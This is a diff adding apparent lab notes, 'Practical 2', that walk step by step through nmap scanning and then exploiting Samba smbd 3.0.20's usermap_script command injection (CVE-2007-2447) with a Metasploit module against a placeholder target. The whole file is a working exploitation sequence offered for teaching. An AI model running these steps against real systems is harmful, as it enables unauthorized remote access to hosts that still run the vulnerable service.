@@ -1,0 +1,15 @@
+Practical 2:
+Exploiting Unix / Linux OS using samba smbd 3.0.20 software hosted on port 445 and port 139 using command injection vulnerability:
+
+1. sudo msfconsole
+2. ping -c 3 targetip
+3. sudo nmap -sS -p139,445 -sV targetip
+4. sudo nmap -sS -p139,445 -sV --script smb-os-discovery.nse targetip
+5. open cvedetails.com and search for samba smbd 3.0.20 Debian 
+6. come back to msfconsole and type:
+search cve-2007-2447
+7. use exploit/multi/samba/usermap_script
+8. show options
+9. set RHOSTS targetip
+10. set RPORT 445
+11. exploit
